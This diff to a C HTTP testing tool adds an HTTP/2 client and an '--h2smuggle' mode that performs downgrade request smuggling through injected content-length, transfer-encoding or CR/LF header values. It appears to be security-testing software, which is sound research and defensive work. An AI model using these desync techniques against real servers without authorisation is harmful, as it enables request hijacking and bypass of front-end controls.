@@ -13,6 +13,7 @@
 #include "rawhttp_/client.h"
 #include "rawhttp_/error.h"
 #include "rawhttp_/fuzz.h"
+#include "rawhttp_/h2.h"
 #include "rawhttp_/io.h"
 #include "rawhttp_/output.h"
 #include "rawhttp_/raw.h"
@@ -139,6 +140,24 @@ static void print_usage(const char *argv0)
             "       --probe             send a plain follow-up GET on the same connection after the \n"
             "                           payload - a wrong-looking response to it is what actually\n"
             "                           confirms a desync happend\n"
+            "\n"
+            "HTTP/2 client - sends one H2 request on stream 1, decodes the response:\n"
+            "       --h2                general HTTP/2 client (uses -X/-H/-d/--path/--smuggle-host)\n"
+            "       --target host:port  where to connect (required with --h2/--h2smuggle)\n"
+            "       --h2c               cleartext h2c prior-knowledge (no TLS/ALPN; default is TLS+ALPN h2)\n"
+            "                           headers are sent verbatim - any bytes, incl. CR/LF, pass through\n"
+            "\n"
+            "HTTP/2 downgrade smuggling - desync an H2 front-end against its HTTP/1.1 back-end:\n"
+            "       --h2smuggle TECH    cl | te | crlf\n"
+            "                             cl   - inject a content-length shorter than the real DATA body\n"
+            "                             te   - inject transfer-encoding: chunked (forbidden in H2)\n"
+            "                             crlf - embed CR/LF in a header value to split the request\n"
+            "       --target host:port  where to connect (required)\n"
+            "       --path PATH         request path (default: /)\n"
+            "       --smuggle-host H    :authority value (default: the --target host)\n"
+            "       --smuggled TEXT     bytes left dangling for the desynced back-end (default: SMUGGLED)\n"
+            "       --cl1 N             h2smuggle cl only: override the advertised content-length\n"
+            "       --h2c               use cleartext h2c instead of TLS+ALPN\n"
             "\n"
             "fuzzing - replays a mutation corpus against a template, diffs vs baseline:\n"
             "       --fuzz FILE         raw request template containing a marker to mutate\n"
@@ -475,6 +494,186 @@ static int run_smuggle_mode(const char *technique_name, const char *target,
     if (have_probe) rh_buf_free(&probe_req);
 
     return rc;
+}
+
+/* --- HTTP/2 downgrade smuggling (and a general H2 client) --- */
+
+/*
+ * Prints a human-readable view of the H2 request we are about to send - the
+ * pseudo-headers plus each regular field, with control bytes shown as \xNN so
+ * an injected CR/LF is visible rather than wrecking the terminal.
+ */
+static void print_h2_field(FILE *fp, const char *name, size_t nl, const char *val, size_t vl)
+{
+    fprintf(fp, "    ");
+    for (size_t i = 0; i < nl; i++)
+    {
+        unsigned char c = (unsigned char)name[i];
+        if (c < 0x20 || c == 0x7f) fprintf(fp, "\\x%02x", c); else fputc(c, fp);
+    }
+    fprintf(fp, ": ");
+    for (size_t i = 0; i < vl; i++)
+    {
+        unsigned char c = (unsigned char)val[i];
+        if (c < 0x20 || c == 0x7f) fprintf(fp, "\\x%02x", c); else fputc(c, fp);
+    }
+    fputc('\n', fp);
+}
+
+static rh_err h2_connect(const char *host, uint16_t port, int h2c, int insecure, rh_transport *t)
+{
+    int fd = -1;
+    rh_err e = rh_tcp_connect(host, port, &fd);
+    if (e != RH_OK) return e;
+
+    if (h2c)
+    {
+        e = rh_transport_tcp_init(t, fd);
+        if (e != RH_OK) { close(fd); return e; }
+        return RH_OK;
+    }
+
+    char neg[16] = {0};
+    e = rh_transport_tls_init_ex(t, fd, host, insecure, "h2", neg, sizeof(neg));
+    if (e != RH_OK) { close(fd); return e; }
+    if (strcmp(neg, "h2") != 0)
+        fprintf(stderr, "[!] warning: server did not negotiate h2 ALPN (got '%s') - "
+                        "sending the HTTP/2 preface anyway\n", neg[0] ? neg : "nothing");
+    return RH_OK;
+}
+
+static void render_h2_response(const rh_h2_response *resp)
+{
+    fprintf(stderr, "--- frames ---\n%.*s", (int)resp->frame_log.len, resp->frame_log.data);
+    if (resp->got_goaway) fprintf(stderr, "[connection GOAWAY, error code %u]\n", resp->error_code);
+    if (resp->got_rst)    fprintf(stderr, "[stream RST_STREAM, error code %u]\n", resp->error_code);
+
+    printf("--- response ---\n");
+    if (resp->status >= 0) printf(":status %d\n", resp->status);
+    printf("%.*s", (int)resp->headers_text.len, resp->headers_text.data);
+    if (resp->body.len)
+    {
+        printf("\n");
+        fwrite(resp->body.data, 1, resp->body.len, stdout);
+        if (resp->body.len && resp->body.data[resp->body.len - 1] != '\n') printf("\n");
+    }
+}
+
+/*
+ * Runs an HTTP/2 request: either a general client (h2_smuggle == NULL, using -X/-H/-d)
+ * or a downgrade-desync preset (h2_smuggle = "cl"|"te"|"crlf"). Both share the same
+ * connect-negotiate-send-decode path; the only difference is where the header
+ * fields and body come from.
+ */
+static int run_h2_mode(const char *h2_smuggle, const char *target, const char *path,
+                       const char *authority_override, const char *smuggled,
+                       const char *method_arg, int h2c, int insecure, long cl1,
+                       const rh_request_header *user_headers, size_t user_header_count,
+                       const void *body, size_t body_len)
+{
+    if (!target)
+    {
+        fprintf(stderr, "[!] error: --h2/--h2smuggle requires --target host:port\n");
+        return 1;
+    }
+
+    char *host = NULL;
+    uint16_t port = 0;
+    rh_err err = rh_raw_parse_target(target, &host, &port);
+    if (err != RH_OK)
+    {
+        fprintf(stderr, "[!] error: invalid --target '%s': %s\n", target, rh_strerror(err));
+        return 1;
+    }
+
+    const char *authority = authority_override ? authority_override : host;
+    const char *scheme    = h2c ? "http" : "https";
+
+    /* Build the field list + body: smuggle preset first (if any), then user -H. */
+    rh_h2_smuggle sm;
+    int have_sm = 0;
+    rh_h2_field *fields = NULL;
+    size_t field_count = 0;
+    const void *req_body = body;
+    size_t req_body_len = body_len;
+    const char *method = method_arg;
+
+    if (h2_smuggle)
+    {
+        rh_h2_smuggle_technique tech;
+        if (rh_h2_smuggle_parse(h2_smuggle, &tech) != RH_OK)
+        {
+            fprintf(stderr, "[!] error: unknown --h2smuggle technique '%s' (want cl, te, crlf)\n", h2_smuggle);
+            free(host);
+            return 1;
+        }
+        err = rh_h2_smuggle_build(tech, smuggled, cl1, &sm);
+        if (err != RH_OK)
+        {
+            fprintf(stderr, "[!] failed to build H2 smuggle payload: %s\n", rh_strerror(err));
+            free(host);
+            return 1;
+        }
+        have_sm = 1;
+        if (sm.have_body) { req_body = (const unsigned char *)sm.body.data; req_body_len = sm.body.len; }
+        if (!method) method = (tech == RH_H2_CRLF) ? "GET" : "POST";
+    }
+    if (!method) method = "GET";
+
+    field_count = (have_sm ? sm.field_count : 0) + user_header_count;
+    if (field_count)
+    {
+        fields = calloc(field_count, sizeof(*fields));
+        if (!fields) { if (have_sm) rh_h2_smuggle_free(&sm); free(host); return 1; }
+        size_t k = 0;
+        if (have_sm) for (size_t j = 0; j < sm.field_count; j++) fields[k++] = sm.fields[j];
+        for (size_t j = 0; j < user_header_count; j++)
+            fields[k++] = (rh_h2_field){ user_headers[j].name, strlen(user_headers[j].name),
+                                         user_headers[j].value, strlen(user_headers[j].value) };
+    }
+
+    rh_h2_request req = {
+        .method = method, .scheme = scheme, .authority = authority, .path = path,
+        .headers = fields, .header_count = field_count,
+        .body = (const unsigned char *)req_body, .body_len = req_body_len,
+    };
+
+    fprintf(stderr, "--- HTTP/2 %s request to %s:%u%s ---\n", method, host, port, h2c ? " (h2c)" : " (TLS)");
+    print_h2_field(stderr, ":method", 7, method, strlen(method));
+    print_h2_field(stderr, ":scheme", 7, scheme, strlen(scheme));
+    print_h2_field(stderr, ":authority", 10, authority, strlen(authority));
+    print_h2_field(stderr, ":path", 5, path, strlen(path));
+    for (size_t j = 0; j < field_count; j++)
+        print_h2_field(stderr, fields[j].name, fields[j].name_len, fields[j].value ? fields[j].value : "", fields[j].value_len);
+    if (req_body_len) fprintf(stderr, "    [DATA body: %zu bytes]\n", req_body_len);
+
+    rh_transport t;
+    err = h2_connect(host, port, h2c, insecure, &t);
+    if (err != RH_OK)
+    {
+        fprintf(stderr, "[!] connect/TLS failed: %s\n", rh_strerror(err));
+        free(fields);
+        if (have_sm) rh_h2_smuggle_free(&sm);
+        free(host);
+        return 1;
+    }
+
+    rh_h2_response resp;
+    err = rh_h2_send(&t, &req, &resp);
+    t.close(&t);
+    free(fields);
+    if (have_sm) rh_h2_smuggle_free(&sm);
+    free(host);
+
+    if (err != RH_OK)
+    {
+        fprintf(stderr, "[!] H2 exchange failed: %s\n", rh_strerror(err));
+        return 1;
+    }
+
+    render_h2_response(&resp);
+    rh_h2_response_free(&resp);
+    return 0;
 }
 
 /*
@@ -918,6 +1117,10 @@ signed main(int argc, char** argv)
     int probe                           = 0;
     int show_timing                     = 0;
 
+    int h2_client                       = 0;      /* --h2: general HTTP/2 client */
+    const char *h2_smuggle              = NULL;   /* --h2smuggle cl|te|crlf */
+    int h2c                             = 0;      /* --h2c: cleartext prior-knowledge */
+
     const char *fuzz_file               = NULL;
     const char *fuzz_marker             = "FUZZ";
 
@@ -1048,6 +1251,18 @@ signed main(int argc, char** argv)
             te_obfs_name = argv[++i];
         }
         else if (strcmp(argv[i], "--probe") == 0) probe = 1;
+        else if (strcmp(argv[i], "--h2") == 0) h2_client = 1;
+        else if (strcmp(argv[i], "--h2c") == 0) h2c = 1;
+        else if (strcmp(argv[i], "--h2smuggle") == 0)
+        {
+            if (i+1 >= argc)
+            {
+                print_usage(argv[0]);
+                free(headers);
+                return 1;
+            }
+            h2_smuggle = argv[++i];
+        }
         else if (strcmp(argv[i], "--timing") == 0) show_timing = 1;
         else if (strcmp(argv[i], "--fuzz") == 0)
         {
@@ -1234,14 +1449,25 @@ signed main(int argc, char** argv)
 
     {
         int mode_count = (raw_file ? 1 : 0) + (smuggle_technique ? 1 : 0) +
-                         (fuzz_file ? 1 : 0) + (scan_file ? 1 : 0);
+                         (fuzz_file ? 1 : 0) + (scan_file ? 1 : 0) +
+                         (h2_client ? 1 : 0) + (h2_smuggle ? 1 : 0);
         if (mode_count > 1)
         {
-            fprintf(stderr, "[!] error: --raw, --smuggle, --fuzz, --scan-file are mutually exclusive\n");
+            fprintf(stderr, "[!] error: --raw, --smuggle, --fuzz, --scan-file, --h2, --h2smuggle "
+                            "are mutually exclusive\n");
             free(headers);
             if (have_data_file_buf) rh_buf_free(&data_file_buf);
             return 1;
         }
+    }
+
+    if (h2_client || h2_smuggle)
+    {
+        int rc = run_h2_mode(h2_smuggle, target, smuggle_path, smuggle_host, smuggled,
+                             method_arg, h2c, insecure, cl1, headers, header_count, body, body_len);
+        free(headers);
+        if (have_data_file_buf) rh_buf_free(&data_file_buf);
+        return rc;
     }
 
     if (raw_file)
